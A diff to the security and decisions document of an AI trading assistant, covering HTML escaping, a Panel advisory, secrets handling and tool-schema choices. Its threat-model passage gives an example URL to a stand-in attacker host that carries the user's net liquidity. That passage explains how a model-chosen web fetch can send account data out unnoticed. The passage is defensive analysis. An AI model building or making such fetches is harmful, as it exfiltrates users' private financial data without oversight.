@@ -246,8 +246,8 @@ vulnerable signature as success.
 | Helper | Path | Escapes |
 |---|---|---|
 | `safe_markdown` | panes we build, and the ChatInterface `renderers` hook | two (markdown-it emits entities, Panel escapes again) |
-| `safe_text` | the System log's monospace lines | two (we escape, Panel escapes) |
-| `escape_markup` | text streamed into a `ChatStep` | one, before a default pane adds the second |
+| `safe_text` | the System log's monospace lines | two, both Panel's since 1.9.6 — on an older Panel there is only the transport one, which is why `pyproject.toml` excludes every affected release |
+| `escape_markup` | text streamed into a `ChatStep` | one, before a default pane adds the second. The exception that ends a step is written by `ChatStep` itself: escaped by Panel since 1.9.6, not before |
 | `safe_toast` | `pn.state.notifications` | one — notyf assigns `innerHTML` and never decodes |
 
 ### 6.5 History and the operator channel
@@ -487,7 +487,7 @@ Dated, so a future reader can tell a decision from a default.
 | 2026-09-14 | The dialog **names a gap and asserts no requirement** | The first fix said "a LMT order needs one", which is untrue of MIDPRICE — the same defect it was fixing, pointed the other way | Never |
 | 2026-09-14 | Zero rejected as a price; negatives kept legal | Zero is what an unset field looks like after a coercion; crude has printed below zero and calendar spreads quote negative | If an instrument legitimately quotes zero |
 | 2026-09-14 | One price formatter across both repositories | Three implementations disagreed on trailing zeros and decimal count; the browser-side table is its twin, tested against it | — |
-| 2026-09-14 | `safe_text` escapes before Panel does | One escape is the wire format; the browser decodes it | Never; the guard test proves the premise |
+| 2026-09-14 | `safe_text` escapes before Panel does | One escape is the wire format; the browser decodes it | **Superseded 2026-12-15** (below): the guard test failed the day Panel fixed its side |
 | 2026-09-14 | Withdrawn rows hidden from search, not marked | The replay path drops them; two paths feeding the model should agree | If the model needs to reason about its own withdrawals |
 | 2026-09-14 | pytest-socket, with an opt-in escape for `live_api` | Local validation cannot prove what the tools endpoint accepts; a block that retires those four tests is worse than no block | — |
 | 2026-09-14 | ClaudIA keeps **its own** pip-audit ignore file | Each repository accepts its own risk; reading the core's would let a line removed there break this gate with no commit here | — |
@@ -511,6 +511,7 @@ Dated, so a future reader can tell a decision from a default.
 | 2026-10-16 | Secrets stay in the protected `.env` and never enter a process environment (CLA-SEC-014, gap #103); an inherited one is removed at startup; `dotenv.load_dotenv` is replaced process-wide after the first read; encryption at rest deferred | OWASP Secrets Management and CWE-526: `load_dotenv` copied the file into every child's environment. The operator chose the protected file over the keychain ("platform agnostic") and option 1 (file only). `crawl4ai` calls `load_dotenv()` bare at import from inside the venv's tree, which finds the repository's file. Live: the VS Code terminal injected `.env` into every process it started until `python.terminal.useEnvFile` was turned off, and the core's `from_env` re-exported the Anthropic key with its own names until it took the host's | The OS keychain, if the operator asks — only `env_file` and the core loader change |
 | 2026-10-18 | `propose_bracket` and `propose_attach` are **non-strict**, validated in-process against their own declared schema (`_schema_defect`) before `_proposal_defect`; the three originals stay strict (gap #36) | The live probe refused the five strict tools on every model tried: 22 union-typed parameters against the API's cap of 16 across all strict schemas in a request, and the internal grammar limit refused every four- or five-strict-tool layout even at 14 — ClaudIA's exact production list included. Anthropic's first remedy: "Mark only critical tools as strict". The loss is constrained decoding; the enforcement is equal, one hop later, in our code, under our tests | The API's budget grows: flip the two flags, re-probe, and `_schema_defect` returns None for them by construction |
 | 2026-10-19 | A bracket preview that IBKR answers in a **2xx body carrying `error`** refuses before the gates (`_stage_bracket`, `RefusedBeforeGatesError`), a seventh pre-gate exit | Measured on the real path with the operator's account: a margin shortfall on 2 ES came back HTTP 200 with `error`, and the core had discarded the body — Touch ID and the dialog would have been spent on an order IBKR had already refused | Never |
+| 2026-12-15 | `safe_text` leaves the escape to Panel, and the Panel version is a **security floor** (gap #125) | Panel 1.9.6 fixed the `Str` pane (GHSA-fwj9-wv8q-h7x9); escaping on both sides showed entities to the user. `pyproject.toml` excludes every release the advisory lists as affected | `test_safe_text_neutralises_html` or `test_lines_are_rendered_as_raw_strings_not_html` fails: the installed Panel is below the floor, or Panel changed `Str` again |
 
 ---
 
@@ -547,7 +548,7 @@ oversight.
   string are whatever the model writes. `https://attacker.example/?d=<net liquidity>` is a
   well-formed public fetch. The destination is model-selected and nothing approves it. The
   URL is streamed into the tool's `ChatStep`, but `collapsed_on_success` is `True` in panel
-  1.9.3, so the step folds away as soon as the fetch succeeds.
+  1.9.6, so the step folds away as soon as the fetch succeeds.
 
   **What the corpus says, measured 2026-09-14 over `data/claudia.db`** (85 sessions,
   2026-06-10 → 2026-09-11; 75 of them called a tool): **60 sessions read account data (80%)
